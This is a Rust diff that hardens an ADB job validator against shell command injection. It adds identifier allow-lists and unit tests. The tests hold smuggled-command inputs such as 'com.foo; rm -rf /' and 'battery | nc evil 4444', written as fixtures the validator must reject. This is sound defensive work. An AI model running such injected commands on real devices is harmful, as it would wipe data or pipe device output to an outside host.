@@ -17,6 +17,48 @@ pub struct ValidationFinding {
     pub suggestion: Option<String>,
 }
 
+fn is_valid_android_package_id(raw: &str) -> bool {
+    if raw.is_empty() || raw.len() > 255 || !raw.contains('.') {
+        return false;
+    }
+    let mut segments = raw.split('.');
+    let Some(first) = segments.next() else {
+        return false;
+    };
+    if first.is_empty()
+        || !first.chars().next().is_some_and(|c| c.is_ascii_alphabetic())
+        || !first.chars().all(|c| c.is_ascii_alphanumeric() || c == '_')
+    {
+        return false;
+    }
+    let mut count = 1usize;
+    for seg in segments {
+        if seg.is_empty() || !seg.chars().all(|c| c.is_ascii_alphanumeric() || c == '_') {
+            return false;
+        }
+        count += 1;
+    }
+    count >= 2
+}
+
+fn is_valid_shell_identifier(raw: &str) -> bool {
+    !raw.is_empty()
+        && !raw.starts_with('-')
+        && raw.len() <= 255
+        && raw
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-'))
+}
+
+fn is_valid_dumpsys_service(raw: &str) -> bool {
+    !raw.is_empty()
+        && !raw.starts_with('-')
+        && raw.len() <= 255
+        && raw
+            .chars()
+            .all(|c| c.is_ascii_alphanumeric() || matches!(c, '.' | '_' | '-' | ':' | '/'))
+}
+
 fn is_boot_critical_partition(part: &str) -> bool {
     matches!(
         part.to_ascii_lowercase().as_str(),
@@ -115,12 +157,48 @@ pub fn validate_job(job: &AndroidJob) -> Vec<ValidationFinding> {
             }
         }
         AndroidOperation::UninstallPackage | AndroidOperation::DisablePackage | AndroidOperation::EnablePackage => {
-            if job.target_path.trim().is_empty() {
+            let pkg = job.target_path.trim();
+            if pkg.is_empty() {
                 out.push(ValidationFinding {
                     severity: ValidationSeverity::Error,
                     code: "MISSING_PACKAGE_ID".to_string(),
                     message: "Android application package ID (e.g. com.example.app) is required.".to_string(),
                     suggestion: None,
+                });
+            } else if !is_valid_android_package_id(pkg) {
+                out.push(ValidationFinding {
+                    severity: ValidationSeverity::Error,
+                    code: "INVALID_PACKAGE_ID".to_string(),
+                    message: format!(
+                        "Invalid Android package ID '{pkg}'; only dot-separated alphanumeric/underscore identifiers are permitted."
+                    ),
+                    suggestion: Some("Example: com.example.app".to_string()),
+                });
+            }
+        }
+        AndroidOperation::DeviceProps | AndroidOperation::Packages => {
+            let target = job.target_path.trim();
+            if !target.is_empty() && !is_valid_shell_identifier(target) {
+                out.push(ValidationFinding {
+                    severity: ValidationSeverity::Error,
+                    code: "INVALID_SHELL_IDENTIFIER".to_string(),
+                    message: format!(
+                        "Unsafe ADB shell identifier '{target}'; shell metacharacters and whitespace are forbidden."
+                    ),
+                    suggestion: Some("Use only letters, digits, '.', '_', or '-'.".to_string()),
+                });
+            }
+        }
+        AndroidOperation::Dumpsys => {
+            let target = job.target_path.trim();
+            if !target.is_empty() && !is_valid_dumpsys_service(target) {
+                out.push(ValidationFinding {
+                    severity: ValidationSeverity::Error,
+                    code: "INVALID_SHELL_IDENTIFIER".to_string(),
+                    message: format!(
+                        "Unsafe dumpsys service name '{target}'; shell metacharacters and whitespace are forbidden."
+                    ),
+                    suggestion: Some("Example: battery, activity, meminfo, or SurfaceFlinger.".to_string()),
                 });
             }
         }
@@ -293,6 +371,24 @@ pub fn validate_job(job: &AndroidJob) -> Vec<ValidationFinding> {
         });
     }
 
+    if matches!(
+        job.operation,
+        AndroidOperation::DeviceProps
+            | AndroidOperation::Packages
+            | AndroidOperation::UninstallPackage
+            | AndroidOperation::DisablePackage
+            | AndroidOperation::EnablePackage
+            | AndroidOperation::Dumpsys
+    ) && job.extra_args.iter().any(|a| !a.trim().is_empty())
+    {
+        out.push(ValidationFinding {
+            severity: ValidationSeverity::Error,
+            code: "UNSAFE_SHELL_EXTRA_ARGS".to_string(),
+            message: "Unvalidated extra_args are not permitted on structured ADB shell/package operations.".to_string(),
+            suggestion: Some("Use structured operation options or explicit `adb shell` with confirmation.".to_string()),
+        });
+    }
+
     if job.dry_run {
         out.push(ValidationFinding {
             severity: ValidationSeverity::Info,
@@ -364,5 +460,133 @@ mod tests {
         let findings = validate_job(&job);
         assert!(findings.iter().any(|f| f.code == "INVALID_SIZE_RANGE"));
         assert!(findings.iter().any(|f| f.code == "INVALID_DATE_FILTER"));
+    }
+
+    #[test]
+    fn blocks_adb_shell_command_injection_and_extra_args() {
+        let mut disable = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::DisablePackage,
+            target_path: "com.foo; rm -rf /sdcard/*".to_string(),
+            ..Default::default()
+        };
+        let findings = validate_job(&disable);
+        assert!(
+            findings
+                .iter()
+                .any(|f| f.code == "INVALID_PACKAGE_ID" && f.severity == ValidationSeverity::Error)
+        );
+
+        disable.target_path = "com.example.valid".to_string();
+        disable.extra_args = vec!["; id".to_string()];
+        let extra_findings = validate_job(&disable);
+        assert!(
+            extra_findings
+                .iter()
+                .any(|f| f.code == "UNSAFE_SHELL_EXTRA_ARGS" && f.severity == ValidationSeverity::Error)
+        );
+
+        let props = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::DeviceProps,
+            target_path: "ro.build.version.release && whoami".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&props)
+                .iter()
+                .any(|f| f.code == "INVALID_SHELL_IDENTIFIER" && f.severity == ValidationSeverity::Error)
+        );
+
+        // Packages, EnablePackage, Dumpsys, UninstallPackage injection + extra_args
+        let pkgs = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::Packages,
+            target_path: "com.foo;id".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&pkgs)
+                .iter()
+                .any(|f| f.code == "INVALID_SHELL_IDENTIFIER" && f.severity == ValidationSeverity::Error)
+        );
+
+        let enable = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::EnablePackage,
+            target_path: "com.foo$(id)".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&enable)
+                .iter()
+                .any(|f| f.code == "INVALID_PACKAGE_ID" && f.severity == ValidationSeverity::Error)
+        );
+
+        let dumpsys = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::Dumpsys,
+            target_path: "battery | nc evil 4444".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&dumpsys)
+                .iter()
+                .any(|f| f.code == "INVALID_SHELL_IDENTIFIER" && f.severity == ValidationSeverity::Error)
+        );
+
+        let mut uninstall = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::UninstallPackage,
+            target_path: "com.foo; rm -rf /".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&uninstall)
+                .iter()
+                .any(|f| f.code == "INVALID_PACKAGE_ID" && f.severity == ValidationSeverity::Error)
+        );
+        uninstall.target_path = "com.example.valid_app".to_string();
+        uninstall.extra_args = vec!["; id".to_string()];
+        assert!(
+            validate_job(&uninstall)
+                .iter()
+                .any(|f| f.code == "UNSAFE_SHELL_EXTRA_ARGS" && f.severity == ValidationSeverity::Error)
+        );
+
+        // Leading dash flags rejected as identifiers
+        let dash_prop = AndroidJob {
+            tool: ToolFamily::Adb,
+            operation: AndroidOperation::DeviceProps,
+            target_path: "-Z".to_string(),
+            ..Default::default()
+        };
+        assert!(
+            validate_job(&dash_prop)
+                .iter()
+                .any(|f| f.code == "INVALID_SHELL_IDENTIFIER" && f.severity == ValidationSeverity::Error)
+        );
+
+        // Valid identifiers pass without validation errors
+        for (op, target) in [
+            (AndroidOperation::DeviceProps, "ro.build.version.release"),
+            (AndroidOperation::Packages, "com.example"),
+            (AndroidOperation::DisablePackage, "com.example.app_1"),
+            (AndroidOperation::EnablePackage, "com.example.app_1"),
+            (AndroidOperation::UninstallPackage, "com.example.app_1"),
+            (AndroidOperation::Dumpsys, "SurfaceFlinger"),
+        ] {
+            let valid = AndroidJob {
+                tool: ToolFamily::Adb,
+                operation: op,
+                target_path: target.to_string(),
+                ..Default::default()
+            };
+            let errs: Vec<_> = validate_job(&valid)
+                .into_iter()
+                .filter(|f| f.severity == ValidationSeverity::Error)
+                .collect();
+            assert!(errs.is_empty(), "{op:?} with '{target}' unexpectedly errored: {errs:?}");
+        }
     }
 }
